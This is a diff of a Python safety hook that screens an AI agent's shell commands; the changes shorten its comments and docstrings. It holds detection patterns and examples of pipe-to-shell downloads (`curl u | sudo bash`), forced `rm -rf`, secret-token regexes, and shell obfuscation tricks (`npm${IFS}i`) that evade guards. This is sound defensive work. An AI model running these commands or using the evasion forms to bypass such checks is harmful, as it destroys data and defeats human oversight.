@@ -147,14 +147,8 @@ REASONS = {
     "vault": "This writes what looks like a secret (a key, token, password or credential URL) into the knowledge vault; redact it first.",
     "exfil": "This URL carries what looks like a secret or encoded data (a key, a long query, a base64 or hex run), and the fetch sends it to that host; check what it holds first.",
 }
-# The secret patterns for vault writes, and brain-capture's step 5 scan: plugin/skills/brain-capture/secret_scan.py
-# and session-retro/harvest.py parse this definition from this file's text, so keep it one `SECRET = re.compile(` of
-# raw r"..." literals with optional re.<FLAG> flags (tests/brain-secret-scan.test.sh). A backstop for its redaction,
-# not a complete list. The scan prints the first 4 characters of each match, so a new alternative starts with a fixed
-# prefix (`Bearer`, `glpat-`), not with secret characters. The credential URL's parts are bounded, so a long run of
-# colons cannot backtrack past the hook timeout. A `key: value` or JSON `"key": "value"` counts only with a value of
-# 8 or more characters holding a letter and a digit, so prose (`the token: see below`, `max_tokens: 100000`) and
-# `[REDACTED]` pass.
+# secret_scan.py and harvest.py parse this text: one re.compile of r"..." literals (tests/brain-secret-scan.test.sh).
+# The scan prints a match's first 4 characters, so an alternative starts with a fixed prefix; URL parts are bounded.
 SECRET = re.compile(r"-----BEGIN|A[KS]IA[0-9A-Z]{16}|gh[pousr]_[A-Za-z0-9]{20,}|github_pat_[A-Za-z0-9_]{22,}"
                     r"|glpat-[A-Za-z0-9_-]{20,}|npm_[A-Za-z0-9]{36}|whsec_[A-Za-z0-9+/=]{20,}|sk-[A-Za-z0-9_-]{20,}"
                     r"|[sr]k_(live|test)_[A-Za-z0-9]{16,}|AIza[0-9A-Za-z_-]{35}|eyJ[A-Za-z0-9_-]{10,}\.eyJ|xox[baprs]-"
@@ -205,8 +199,7 @@ TEMP = ("/tmp/", "/private/tmp/", "/var/folders/", "TMPDIR/")
 
 
 def session_temp():
-    """The session's own `$TMPDIR` as written and resolved, each ending in `/`, when it is absolute and covers
-    neither the home directory nor the working directory: a TMPDIR of `/` or `$HOME` would make every path scratch."""
+    """The session's `$TMPDIR` unless it covers home or cwd: a TMPDIR of `/` or `$HOME` would make every path scratch."""
     t = os.environ.get("TMPDIR") or ""
     if not os.path.isabs(t):
         return ()
@@ -237,21 +230,13 @@ def command(raw):
 
 
 def view(cmd, newline, quotes_to_space=False, join_commas=False, shell_ws=False):
-    """JSON-unescape, then delete every backslash and `$`, and either delete quotes (so `np""m`, `\\git`,
-    `-\\-force` and `$'-f'` read as the word the shell runs) or turn them into spaces (so a quoted value
-    such as `alias.p='push -f'` keeps its words apart). Braces go and commas split words, so a brace
-    expansion such as `{-f,}` shows the words it expands to; join_commas drops commas, so `-{,f}` reads `-f`.
-    First `$IFS` and any `${IFS...}` become a space, `${X:-word}` its word, the positional parameters
-    `$1`-`$9`, `$@` and `$*` (empty in a tool call) nothing, and `\\x66` or `\\146` inside `$'...'` its
-    character, so `npm${IFS}i`, `npm$IFS$9i`, `np${X:-m}` and `$'-\\x66'` read `npm i`, `npm i`, `npm` and `-f`."""
+    """The command as the words the shell runs: `np""m`, `npm${IFS}i`, `np${X:-m}`, `$'-\\x66'`, `{-f,}` read plainly."""
     s = re.sub(r"\$\{IFS[^}]*\}|\$IFS", " ", cmd)
     s = re.sub(r"\$\{\w+:?[-+=?]([^}]*)\}", r"\1", s)
     s = re.sub(r"\$(?:[1-9@*]|\{[1-9@*]\})", "", s)
     s = re.sub(r"\$'[^']*'", lambda m: re.sub(r"\\\\(?:x([0-9a-fA-F]{1,2})|([0-7]{1,3}))",
                lambda e: chr(int(e.group(1), 16) if e.group(1) else int(e.group(2), 8)), m.group(0)), s)
     # One pass over the JSON escape pairs, so the shell's `\rm` (JSON `\\rm`) is not read as `\r` + `m`.
-    # With shell_ws, the shell's own `\n`, `\r`, `\t` (JSON `\\n`) also break or space, as `$'ls\nrm'`,
-    # `printf 'ls\nrm' | sh` or `eval` would run them; the caller checks both readings.
     esc = {None: " ", "n": newline, "r": " ", "t": " "}  # None: a backslash-newline continuation
     s = re.sub(r"(\\\\\\n)|\\\\([nrt])|\\(.)", lambda m: " " if m.group(1) else (
         (esc[m.group(2)] if shell_ws else m.group(0)) if m.group(2) else esc.get(m.group(3), m.group(0))), s)
@@ -266,13 +251,7 @@ def short(x, c):
 
 
 def starts(words):
-    """Indices of the words in command position: the first word of a segment, a word after a PRECMD word
-    that is itself in command position (`-exec` anywhere; matched by its name, so `/usr/bin/env` counts,
-    and `echo watch rm` is no command) and its options (past the value of a PRE_VALUE option:
-    `sudo -u x rm`; past the first operand of a POSITIONAL word, `timeout 5 -- rm`;
-    `command -v` only looks a name up), after a keyword in command position (`then rm`), after a shell's
-    `-c` (`sh -c "rm -rf x"` once quotes are dropped), or after a leading `NAME=value`. A word anywhere
-    else is an argument, so a mention (`grep -rn "git add"`, `-m "rm -rf"`) is not a command."""
+    """Indices of the words in command position, so a mention (`grep -rn "git add"`) is no command."""
     out, at, pre, value, shell = [], False, None, False, False
     for i, x in enumerate(words):
         here = at or i == 0
@@ -300,8 +279,7 @@ def long(x, name):
 
 
 def git_subs(words, pos=None, where=False):
-    """(subcommand, the words after it) for each `git` in a segment, past its global options; with pos,
-    only a `git` at one of those indices. With where, (subcommand, words, the `-C` directories in order)."""
+    """(subcommand, the words after it[, the `-C` dirs with where]) for each `git` past its global options."""
     for i, w in enumerate(words):
         if (pos is not None and i not in pos) or not re.search(r"(^|/)git$", w):
             continue
@@ -315,10 +293,7 @@ def git_subs(words, pos=None, where=False):
 
 
 def destroys(words, pos=None):
-    """`git reset --hard`, a forced `git clean` that is not a dry run, `git checkout` of the whole tree or
-    with `-f`, `git switch -f`/`--discard-changes`, `git restore` of the whole tree unless it only
-    unstages (`--staged` without `--worktree`), `git rm -f`, `git stash drop`/`clear`, or `find ... -delete`;
-    each in command position. pos is starts(words) when the caller has it already, here and in the checks below."""
+    """A git or `find -delete` command that discards work; pos is starts(words) when the caller has it, here and below."""
     pos = starts(words) if pos is None else pos
     for sub, rest in git_subs(words, pos):
         whole = any(x in WHOLE_TREE for x in rest)
@@ -367,9 +342,7 @@ LOCAL_PROJECT = re.compile(r"\.(\[[\w,.-]*\])?/?")
 
 
 def installs(words, pos=None):
-    """The ask-log rule for a PKG manager with its subcommand and a package (`install`; the project itself, `pip
-    install -e .`, is none), an UPDATE_ALL manager's `update` (`install-update`), or `npx -y`/`--yes` with a package
-    (`install`), in command position; None otherwise."""
+    """The ask-log rule for a package install or whole-project update in command position; `pip install -e .` is none."""
     for i in starts(words) if pos is None else pos:
         name, rest = words[i].rsplit("/", 1)[-1], words[i + 1:]
         ops = [x for k, x in enumerate(rest) if not x.startswith("-") and (k == 0 or rest[k - 1] not in PKG_VALUE)]
@@ -381,8 +354,7 @@ def installs(words, pos=None):
                for m, s in PKG):
             return "install"
         if re.fullmatch(r"python[\d.]*", name):
-            # Interpreter options before -m, up to `--`. In a short-option cluster the first m, X or W decides:
-            # m takes the rest as its module (`-Im pip`, `-mpip`), X and W take it as their value, or the next word.
+            # In a cluster the first m, X or W takes the rest (`-Im pip`, `-mpip`) or the next word as its value.
             j, mod = 0, None
             while j < len(rest) and rest[j].startswith("-") and rest[j] != "--":
                 opt = re.fullmatch(r"-[A-Za-z]*?([mXW])(\S*)", rest[j])
@@ -434,8 +406,7 @@ def infra(words, pos=None):
     return False
 
 
-# Closed table: (command, the first operand words, REASONS key, rule name for the ask log). The words are a prefix
-# of the operands, past option values (CLI_VALUE), so `gh pr list --search merge` is no merge.
+# (command, operand prefix past CLI_VALUE values, REASONS key, ask-log rule); `gh pr list --search merge` is no merge.
 CLASSES = [
     ("docker", ("system", "prune"), "containers", "docker-system-prune"),
     ("docker", ("volume", "rm"), "containers", "docker-volume-rm"),
@@ -466,8 +437,7 @@ CLI_VALUE = {"docker": {"-H", "--host", "-c", "--context", "--config", "-l", "--
 # Commands whose dry run changes nothing, so it passes.
 DRY_RUN = {"npm", "pnpm", "yarn", "cargo", "aws"}
 DB_CLIENTS = {"psql", "mysql", "mariadb", "sqlite3"}
-# Commands that run a command they are given in a container, a pod or on another host (`docker exec db psql`,
-# `kubectl exec pod -- psql`, `ssh host "psql ..."`): a database client after one is run, wherever it stands.
+# Commands that run a given command elsewhere (`docker exec db psql`, `ssh host "psql ..."`).
 REMOTE = {"docker", "podman", "nerdctl", "docker-compose", "kubectl", "oc", "ssh"}
 # `drop` or `truncate` as a word of its own: not `dropbox`, `drop.sql`, `--add-drop-table`.
 SQL_DROP = re.compile(r"(?<![\w.-])(?:drop|truncate)(?![\w.-])", re.I)
@@ -479,8 +449,7 @@ RUN_INTERP = re.compile(r"python[0-9.]*|perl|ruby|node|php")
 GH_API_WRITE = re.compile(r"(?:^|/)(?:pulls/[^/]+/merge|merges|git/refs(?:/.*)?|actions/workflows/[^/]+/dispatches"
                           r"|actions/(?:runs|jobs)/[^/]+/rerun(?:-failed-jobs)?|(?:[^?]*/)?(?:secrets|variables)(?:/[^/?]*)?)/?"
                           r"(?:\?.*)?$")
-# GraphQL mutations that merge, approve or move a ref; a view drops the braces, so `mutation{mergePullRequest` is
-# one word and only the end is bounded (`addPullRequestReviewThreadReply` is no review).
+# A view drops braces (`mutation{mergePullRequest` is one word), so only the end is bounded.
 GH_GRAPHQL = re.compile(r"(?:mergePullRequest|enablePullRequestAutoMerge|addPullRequestReview|submitPullRequestReview"
                         r"|mergeBranch|updateRefs?|deleteRef)(?![A-Za-z])")
 # `gh api` options whose value is the next word, so it is not read as the endpoint.
@@ -489,8 +458,7 @@ GH_API_VALUE = {"-X", "--method", "-H", "--header", "-f", "--raw-field", "-F", "
 
 
 def gh_request(rest):
-    """(method, endpoint) of `gh api` (rest: the words after `gh`): the last `-X`/`--method`, upper-cased, else POST
-    once a field or `--input` is given (gh's default), else GET; the endpoint without a leading `/`."""
+    """(method, endpoint) of `gh api`: the last `-X`, else POST once a field or `--input` is given (gh's default)."""
     method, endpoint, k = None, "", rest.index("api") + 1
     for j, x in enumerate(rest):
         m = re.fullmatch(r"(-X|--method)=?(.*)", x)
@@ -507,9 +475,7 @@ def gh_request(rest):
 
 
 def gh_api(rest):
-    """The ask-log rule when `gh api` (rest: the words after `gh`) changes a remote, None for a read: any DELETE, or
-    a PUT, POST or PATCH to a GH_API_WRITE endpoint, to a pull request's reviews with an APPROVE event, or to a
-    repository with a visibility or private field."""
+    """The ask-log rule when `gh api` changes a remote, None for a read."""
     method, endpoint = gh_request(rest)
     if method == "DELETE":
         return "gh-api-delete"
@@ -526,8 +492,7 @@ def gh_api(rest):
 
 
 def gh_mutates(line):
-    """`gh api graphql` in command position (or after a runner) and a GH_GRAPHQL mutation in the same `&&` chain
-    link: a view splits the query at its brackets, so the mutation name may sit in a segment of its own."""
+    """`gh api graphql` and a mutation in one `&&` link: a view splits the query at its brackets."""
     for chain in line.split("&&"):
         if not GH_GRAPHQL.search(chain):
             continue
@@ -540,8 +505,7 @@ def gh_mutates(line):
 
 
 def remote_names(words):
-    """Base names of the words after a REMOTE command in command position: the command it runs elsewhere is among
-    them. Empty when the segment has no REMOTE command."""
+    """Base names of the words after a REMOTE command in command position; empty without one."""
     for i in exec_positions(words):
         if words[i].rsplit("/", 1)[-1] in REMOTE:
             return {w.rsplit("/", 1)[-1] for w in words[i + 1:]}
@@ -549,8 +513,7 @@ def remote_names(words):
 
 
 def run_positions(words, pos=None):
-    """Command positions, plus the word past RUNNERS and their options (`pnpm exec npm publish`, `npx npm publish`).
-    The runner's own position stays, so `pnpm publish` is still pnpm's."""
+    """Command positions plus the word past RUNNERS (`pnpm exec npm publish`); the runner's own position stays."""
     out = []
     for i in starts(words) if pos is None else pos:
         out.append(i)
@@ -564,8 +527,7 @@ def run_positions(words, pos=None):
     return out
 
 
-# Runners that run the command they are given: (runner, the subcommand words that run it, empty when the runner
-# itself does): `pnpm exec rm`, `npx rm`, `uv run rm`, `bundle exec rm`, `direnv exec . rm`, `op run -- rm`.
+# (runner, the subcommand words that run a given command; empty when the runner itself does, `npx rm`).
 RUN_FORMS = {"npx": (), "bunx": (), "pnpx": (), "uvx": (), "dotenv": (), "pnpm": ("exec", "dlx"), "npm": ("exec", "x"),
              "yarn": ("exec", "dlx"), "bun": ("exec", "x"), "uv": ("run",), "poetry": ("run",), "pipenv": ("run",),
              "pdm": ("run",), "hatch": ("run",), "bundle": ("exec",), "mise": ("exec", "x"), "op": ("run",),
@@ -573,16 +535,12 @@ RUN_FORMS = {"npx": (), "bunx": (), "pnpx": (), "uvx": (), "dotenv": (), "pnpm":
              "env-cmd": ()}
 # Runner options whose value is the next word (`uv run --with x rm`, `yarn --cwd exec add`: `exec` is the value).
 RUN_VALUE = PM_VALUE | {"--cwd", "--package", "--with", "--python", "--project", "--directory", "--env-file", "--from"}
-# Options that take a value for some runners only (`npx -p pkg rm`, `dotenv -e .env rm`, but `uv run -v rm` is verbose
-# and `poetry -v run` names the subcommand): the word after is a value and a command, unless it is the subcommand.
+# A value for some runners only (`npx -p pkg rm`; `uv run -v rm` is verbose): the next word is a value and a command.
 RUN_MAYBE = {"-p", "-e", "-v"}
 
 
 def exec_positions(words, pos=None):
-    """Command positions, plus the command a RUN_FORMS runner in command position runs: the first word past its
-    subcommand and options (past the directory of `direnv exec`), the word after a RUN_MAYBE option among them, and
-    the word after a later `--` (`mise x node@20 -- rm`). A word found so is checked as a runner in turn
-    (`dotenv -- pnpm exec rm`)."""
+    """Command positions plus what a RUN_FORMS runner runs, checked as a runner in turn (`dotenv -- pnpm exec rm`)."""
     out = list(starts(words) if pos is None else pos)
     dash, nxt = len(words), [0] * (len(words) + 1)  # nxt[k]: the first `--` at or after k, by one backward pass
     nxt[-1] = dash
@@ -626,8 +584,7 @@ def exec_positions(words, pos=None):
 
 
 def classes(words, pos=None):
-    """(REASONS key, rule name) for a command from CLASSES or one of the cloud and redis forms below, in command
-    position or after RUNNERS; None otherwise. A dry run of a DRY_RUN command passes, as does `--help`."""
+    """(REASONS key, rule name) for a CLASSES, cloud or redis command; a DRY_RUN dry run and `--help` pass."""
     for i in run_positions(words, pos):
         name, rest = words[i].rsplit("/", 1)[-1], words[i + 1:]
         values = CLI_VALUE.get(name, ())
@@ -636,8 +593,7 @@ def classes(words, pos=None):
             continue
         ops = [x for k, x in enumerate(rest) if not x.startswith("-") and (k == 0 or rest[k - 1] not in values)]
         flags = {x.split("=")[0] for x in rest if x.startswith("-")}
-        # `--dry-run=false` and `--dry-run false` (npm reads the next word as the value) are no dry run; the last
-        # occurrence wins, as in npm (`--dry-run --dry-run=false` publishes).
+        # npm reads `--dry-run false` as a value and lets the last occurrence win (`--dry-run --dry-run=false` publishes).
         off = ("false", "0", "no")
         runs = [x.split("=")[-1].lower() not in off if "=" in x
                 else not (k + 1 < len(rest) and rest[k + 1].lower() in off)
@@ -681,9 +637,7 @@ def classes(words, pos=None):
 
 
 def drops_data(line):
-    """A database client in command position, or run through a REMOTE command, and `DROP` or `TRUNCATE` as a word
-    in the same `&&` chain link: the statement may sit in `-c`, after a `;` inside it, or come through a pipe. `&&`
-    splits the line because a view keeps no quotes; SQL rarely holds `&&`, while `;` and `||` are common in it."""
+    """A database client and `DROP`/`TRUNCATE` in one `&&` link: SQL rarely holds `&&`, while `;` and `||` are common."""
     for chain in line.split("&&"):
         if not SQL_DROP.search(chain):
             continue
@@ -695,8 +649,7 @@ def drops_data(line):
 
 
 def flushes_redis(line):
-    """`FLUSHALL` or `FLUSHDB` and `redis-cli` (in command position or after a REMOTE command) in one `&&` link, so
-    a flush piped in (`echo FLUSHALL | redis-cli`, `... | docker exec -i cache redis-cli`) asks too."""
+    """`FLUSHALL`/`FLUSHDB` and `redis-cli` in one `&&` link, so a flush piped in (`echo FLUSHALL | redis-cli`) asks."""
     for chain in line.split("&&"):
         if not re.search(r"(?<![\w.-])(?:flushall|flushdb)(?![\w.-])", chain, re.I):
             continue
@@ -708,9 +661,7 @@ def flushes_redis(line):
 
 
 def runs_download(line):
-    """`curl` or `wget` in command position piped, directly or through other commands, into a shell in command
-    position (`curl u | sudo bash`), or run inside `$(...)` or `<(...)` handed to a shell or `eval`
-    (`sh -c "$(curl u)"`, `bash <(curl u)`). `||` is no pipe."""
+    """`curl`/`wget` piped into a shell (`curl u | sudo bash`) or handed to one (`bash <(curl u)`, `eval "$(curl u)"`)."""
     parts = re.split(r"([;&|()`])", line.replace("&&", ";").replace("||", ";").replace("|&", "|"))
     piped, before = False, []
     for k in range(0, len(parts), 2):
@@ -742,25 +693,21 @@ def runs_download(line):
 # A test file of the project; one under node_modules/, vendor/ or .venv/ is a dependency's.
 TEST_PATH = re.compile(r"^(?!(?:.*/)?(?:node_modules|vendor|\.venv)/).*?"
                        r"(?:(^|/)(tests?|__tests__|specs?)(/|$)|\.(test|spec|cy)\.[^/]+$|(^|/)test_[^/]*\.py$|_test\.go$)")
-# A marker that skips or focuses a test (`it.skip(`, `.only(`, `@pytest.mark.skip`, vitest's `it.skipIf(`,
-# Playwright's `test.fixme(`, Rust's `#[ignore]`); `model.fit(` is none.
+# A marker that skips or focuses a test (`it.skip(`, `@pytest.mark.skip`, Rust's `#[ignore]`); `model.fit(` is none.
 SKIP_MARK = re.compile(r"\b(?:it|test|describe)\.(?:skip|skipIf|fixme)\(|(?<![\w.])(?:xit|xtest|xdescribe|fit|fdescribe)\(|"
                        r"\.only\(|@pytest\.mark\.(?:skip|xfail)|pytest\.skip\(|@unittest\.skip|@Disabled|@Ignore|\bt\.Skip|"
                        r"#\[ignore\b")
-# A test runner's config, and the keys and options in it that leave tests out of the run (Jest, Playwright, Cypress,
-# pytest). A bare `exclude` is no marker: ruff, mypy and Vite use it for other things.
+# A test runner's config; in TEST_EXCLUDE a bare `exclude` is no marker: ruff, mypy and Vite use it for other things.
 TEST_CONFIG = re.compile(r"(^|/)(?:(?:jest|vitest|vite|playwright|cypress)\.config\.[cm]?[jt]s|pytest\.ini|tox\.ini|"
                          r"setup\.cfg|pyproject\.toml|conftest\.py|package\.json)$")
-# pytest's `--ignore`/`--deselect` count on a line that names pytest or addopts, or as a quoted item of an addopts list;
-# `flake8 --ignore` and `nodemon --ignore` are no test exclusion.
+# pytest's `--ignore` counts only near pytest or addopts: `flake8 --ignore` and `nodemon --ignore` exclude no test.
 TEST_EXCLUDE = re.compile(r"(?m)\b(?:testPathIgnorePatterns|modulePathIgnorePatterns|testIgnore|excludeSpecPattern|"
                           r"collect_ignore(?:_glob)?|norecursedirs)\b"
                           r"|^(?:(?=[^\n]*(?:pytest|addopts))[^\n]*?|[ \t]*[\"'])--(?:ignore(?:-glob)?|deselect)(?![\w-])")
 
 
 def drops_tests(words, pos=None):
-    """`rm` or `git rm` of a test file, or `mv` of one to `.bak`, `.disabled` or `.skip`, in command position;
-    a path in a temp directory is none."""
+    """`rm`/`git rm` of a test file, or `mv` of one to `.bak`, `.disabled` or `.skip`; temp paths pass."""
     pos = starts(words) if pos is None else pos
     for i in pos:
         name = words[i].rsplit("/", 1)[-1]
@@ -774,15 +721,11 @@ def drops_tests(words, pos=None):
                for sub, rest in git_subs(words, pos))
 
 
-# Facts about the Bash line that a view no longer shows, set by main() before the scan: the hook's cwd, whether the
-# command names `$TMPDIR` (a view drops `$`, so `$TMPDIR/x` reads `TMPDIR/x`) and whether it changes directory.
+# Facts about the Bash line that a view no longer shows (it drops `$`), set by main() before the scan.
 LINE = {"cwd": None, "tmpdir": False, "cd": True, "vars": True, "pushvar": True, "elsewhere": True, "pushcfg": True}
-# The only `$TMPDIR` forms that name the temp root: `$TMPDIR` or `${TMPDIR}` followed by `/` or the word's end (in
-# the JSON-escaped command a closing quote or a break reads `\"`, `\n`, `\t`, `\r`). `${TMPDIR/a/b}`, `${TMPDIR:-x}`,
-# `$TMPDIR:h` or `${TMPDIR}\..` count as any other expansion.
+# Only `$TMPDIR`/`${TMPDIR}` before `/` or the word's end name the temp root; `${TMPDIR:-x}` is any other expansion.
 TMPDIR_REF = re.compile(r"\$(?:TMPDIR|\{TMPDIR\})(?=[/\s'\";&|()<>`]|\\[\"ntr]|$)")
-# A push whose own command (up to `;`, `&`, `|` or a JSON `\n`; a `\`-newline continuation joins) holds `$` or a
-# backquote: the views drop `$`, so its refspec cannot be read.
+# A push whose own command holds `$` or a backquote: the views drop `$`, so its refspec cannot be read.
 PUSH_VAR = re.compile(r"\bpush\b(?:[^;&|\\$`]|\\(?!n))*[$`]")
 # A file-descriptor copy (`2>&1`, `>&2`, `<&0`, `2>&-`): one redirect word whose target is attached.
 FD_DUP = re.compile(r"(\d*[<>])&(\d+-?|-)(?=[\s;&|()`]|$)")
@@ -790,16 +733,13 @@ FD_DUP = re.compile(r"(\d*[<>])&(\d+-?|-)(?=[\s;&|()`]|$)")
 AMP_REDIRECT = re.compile(r"[<>]&|&>|\|&")
 # Commands that hand an `rm` after them operands the line does not show (stdin, `:::` lists, find's matches).
 FEEDERS = {"xargs", "parallel", "-exec", "-execdir"}
-# Dependency and build directories a tool regenerates: `rm -rf` of one inside the working directory passes when git
-# ignores it (regen_ignored()).
+# Directories a tool regenerates: `rm -rf` of one inside the working directory passes when git ignores it.
 REGEN = {"node_modules", ".venv", "dist", "build", ".next", "target", "__pycache__"}
 REDIRECT_WORD = re.compile(r"\d*(?:>>?|<<?|>\||<>)&?|&>>?")
 
 
 def temp_roots():
-    """Realpaths of the temp roots: /tmp, /var/tmp, and $TMPDIR when its realpath lies strictly inside one of those or
-    inside macOS's per-user `/var/folders`. A project's settings `env` block reaches the hook's environment, so a
-    TMPDIR anywhere else (a project's parent, `~/Documents`, `$HOME`) would make the paths under it scratch."""
+    """A project `env` block reaches the hook, so $TMPDIR counts only inside /tmp, /var/tmp or /var/folders."""
     roots = {os.path.realpath(r) for r in ("/tmp", "/var/tmp")}
     t = os.environ.get("TMPDIR") or ""
     if os.path.isabs(t):
@@ -811,11 +751,7 @@ def temp_roots():
 
 
 def disposable(op):
-    """An `rm -rf` operand that may go without a question: strictly inside a temp root (temp_roots()), or a REGEN
-    directory inside the working directory that git ignores (regen_ignored()). Never with a glob, `..` or `~`, never the working directory or one that
-    holds it; symlinks are resolved, so a link that leads out of a temp root or the project asks. A relative operand
-    needs the hook's cwd and a line without `cd`. A line with any other expansion (`$X`, `${X}`, `$(…)`, a backquote)
-    passes nothing: the views drop `$`, so `/tmp/$X` would read `/tmp/X` while X may be empty or `../..`."""
+    """An `rm -rf` operand inside a temp root or an ignored REGEN dir; with `$X` the view reads `/tmp/X`, so none is."""
     if not op or LINE["vars"] or re.search(r"[*?\[\]~]|(^|/)\.\.(/|$)", op):
         return False
     cwd = LINE["cwd"]
@@ -841,11 +777,7 @@ def disposable(op):
 
 
 def regen_ignored(real):
-    """A REGEN directory (real: its resolved path) that the repository holding it ignores and that holds no tracked
-    file, so a tracked `build/` or `dist/` is source and asks. The repository is the one at or above the nearest
-    existing ancestor, so a nested checkout that the outer one ignores answers for its own files. Outside a
-    repository, or when git fails or runs out of time (git_timeout(), IGNORE_MAX), the answer is False: this is a
-    pass exception, so doubt asks."""
+    """Ignored and holding no tracked file (a tracked `build/` is source); a pass exception, so any git doubt is False."""
     d = os.path.dirname(real)
     while d != os.path.dirname(d) and not os.path.isdir(d):
         d = os.path.dirname(d)
@@ -860,9 +792,7 @@ def regen_ignored(real):
 
 
 def removes_line(line, fed):
-    """removes() over a view, with each FD_DUP redirect kept as one word, so `rm -rf /tmp/x 2>&1 /etc` shows `/etc`
-    as an operand. A piece of the line (between `;`, `&&`, `||`, parentheses and backquotes) that still holds an
-    AMP_REDIRECT asks for any `rm -rf` in it: `rm -rf /tmp/x &> /dev/null /etc` splits at that `&`."""
+    """removes() with FD_DUP kept whole (`2>&1 /etc` shows `/etc`); an AMP_REDIRECT piece asks for any `rm -rf`."""
     for piece in re.split(r";|&&|\|\||[()`]", FD_DUP.sub(r"\1\2", line)):
         closed = AMP_REDIRECT.search(piece) is not None
         for seg in re.split(r"[&|]", piece):
@@ -873,10 +803,7 @@ def removes_line(line, fed):
 
 
 def removes(words, at, fed, closed=False):
-    """`rm` in command position (any word, with text fed to a shell) with a recursive and a force flag, unless every
-    operand is disposable(); a bare `rm -rf` (`xargs rm -rf`) asks. The operands run to the next `rm` or the segment's
-    end, past redirects (`2>/dev/null`); after `--` every word is an operand, so `rm -- -rf` is no force. After a
-    FEEDERS word (`xargs rm -rf /tmp/x`) the operands are unknown, so it asks; closed (removes_line()) asks too."""
+    """`rm` with recursive and force flags unless every operand is disposable(); after FEEDERS the operands are unknown."""
     found = [i for i, x in enumerate(words) if (i in at or fed) and re.search(r"(^|/)rm$", x)]
     for n, i in enumerate(found):
         rec = rmf = ended = skip = False
@@ -917,8 +844,7 @@ def push_dir(dirs=()):
 
 
 def current_branch(dirs=()):
-    """The branch checked out in push_dir(dirs), from one bounded git call per directory; None when there is no cwd,
-    no repository, a detached HEAD or git fails."""
+    """The branch checked out in push_dir(dirs), cached per directory; None on a detached HEAD or a git failure."""
     d = push_dir(dirs)
     if d is None:
         return None
@@ -941,8 +867,7 @@ def git_out(d, *args):
 
 
 def push_mode(dirs=()):
-    """push.default of the repository at push_dir(dirs), lower case; "" when unset, outside a repository or when git
-    fails. One git call per directory."""
+    """push.default at push_dir(dirs), lower case, cached per directory; "" when unset or git fails."""
     d = push_dir(dirs)
     if d is None or not os.path.isdir(d):
         return ""
@@ -952,8 +877,7 @@ def push_mode(dirs=()):
 
 
 def upstream_default(branch, dirs=()):
-    """Under push.default `upstream` (or its old name `tracking`), the push of branch without a destination goes to
-    its upstream (`branch.<name>.merge`), checked out or not: True when that is a DEFAULT_BRANCHES branch."""
+    """Under push.default `upstream` (old name `tracking`) a push without destination goes to the branch's upstream."""
     if not branch or push_mode(dirs) not in UPSTREAM_MODES:
         return False
     merge = git_out(push_dir(dirs), "config", "--get", "branch.%s.merge" % branch)
@@ -961,8 +885,7 @@ def upstream_default(branch, dirs=()):
 
 
 def matching_default(dirs=()):
-    """Under push.default `matching`, a push without a refspec updates every branch that exists locally and on the
-    remote: True when a DEFAULT_BRANCHES branch exists as both `refs/heads/<b>` and `refs/remotes/<remote>/<b>`."""
+    """Under push.default `matching` a push without a refspec updates every branch that exists locally and remotely."""
     if push_mode(dirs) != "matching":
         return False
     names = sorted(DEFAULT_BRANCHES)
@@ -974,19 +897,7 @@ def matching_default(dirs=()):
 
 
 def pushes_default(rest, dirs=()):
-    """`git push` (rest: the words after `push`) that updates or deletes a DEFAULT_BRANCHES branch: a refspec whose
-    destination is one (`main`, `HEAD:main`, `feat:main`, `refs/heads/main`, `:main`, `--delete origin main`),
-    `--all`/`--branches`, or no refspec or `HEAD` while the pushed repository (cwd, or where its `git -C` dirs
-    lead) has one checked out. A refspec the view cannot pin asks too: one with `*`, a bare `:` (matching branches),
-    any push whose own command holds `$` or a backquote (LINE["pushvar"]: the view dropped them), and a no-refspec or
-    `HEAD` push on a line with `cd`, `--git-dir` or `--work-tree` (LINE["elsewhere"]), whose repository the hook
-    cannot tell. `heads/main` and `main^{}` read `main`. A dry run (`-n`,
-    `--dry-run`, not an option's value as in `-o -n`) and a tags-only push pass. push.default can send a push
-    elsewhere: with no refspec, `upstream`/`tracking` pushes the checked-out branch to its upstream and `matching`
-    every branch on both sides (upstream_default(), matching_default()); a refspec without `:` other than `HEAD`
-    (`git push origin feat`) goes to that branch's upstream under `upstream` too. A `push.default` on the line
-    (`git -c push.default=… push`, LINE["pushcfg"]) cannot be read, so such a push asks. A git failure there is no
-    hit: the checks before it already ran."""
+    """A `git push` that updates or deletes a default branch; a refspec or push.default the view cannot pin asks."""
     ops, flags, k = [], [], 0
     while k < len(rest):
         x = rest[k]
@@ -1025,9 +936,7 @@ def pushes_default(rest, dirs=()):
 
 
 def scan_cost(line):
-    """What scan() will spend on this view: each check walks a segment's words once per command-position word
-    (exec_positions: a runner adds the command it runs). Linear to compute, so a command built to outlast the hook
-    timeout is caught before the scan starts. With text fed to a shell (shell_fed()) every word is a position."""
+    """scan()'s cost, computed linearly, so a command built to outlast the hook timeout is caught first."""
     total, fed = 0, shell_fed(line)
     for seg in re.split(r"[;&|()`]", line):
         words = [w for w in re.split(r"[ \t\n]+", seg) if w]
@@ -1035,8 +944,7 @@ def scan_cost(line):
     return total
 
 
-# Commands that may run text they are given as code (`echo "npm i x" | sh`, `ssh host "npm i x"`), with RUN_SHELL,
-# RUN_INTERP and REMOTE.
+# Commands that may run text as code (`echo "npm i x" | sh`), with RUN_SHELL, RUN_INTERP and REMOTE.
 TEXT_RUNNERS = {"eval", "source", ".", "xargs", "parallel", "su", "script", "trap", "alias"}
 # Commands that run git hooks, directly or through a package script (`pnpm commit --no-verify`).
 HOOK_RUNNERS = {"git", "pre-commit", "prek", "lefthook", "husky", "npm", "pnpm", "yarn", "bun", "npx"}
@@ -1052,15 +960,12 @@ def git_runs(words, pos):
 
 
 def feeds(names):
-    """Among the base names of a line's command-position words, one that may run text as code: a shell, an
-    interpreter, a REMOTE or a TEXT_RUNNERS command. A line with one is scanned word by word, wherever a word stands."""
+    """A command name that may run text as code; a line with one is scanned word by word."""
     return any(RUN_SHELL.fullmatch(n) or RUN_INTERP.fullmatch(n) or n in REMOTE or n in TEXT_RUNNERS for n in names)
 
 
 def shell_fed(line):
-    """A shell in command position that reads its script from a pipe (`echo "rm -rf x" | sh`, `|&`, also inside a
-    group: `| (sh)`, `| (cd /; sh)`), a here-string (`bash <<< "rm -rf x"`) or a process substitution (`sh <(…)`,
-    `sh < <(…)`). `||` is no pipe. Every word of such a line counts as a command for every category."""
+    """A shell reading its script from a pipe (`| (sh)` too), a here-string or `<(…)`; then every word is a command."""
     parts = re.split(r"([;&|()`])", line.replace("&&", ";").replace("||", ";").replace("|&", "|"))
     piped = False
     # One entry per open `(`: whether a pipe feeds the group, so every command in it, up to its `)`, reads the pipe.
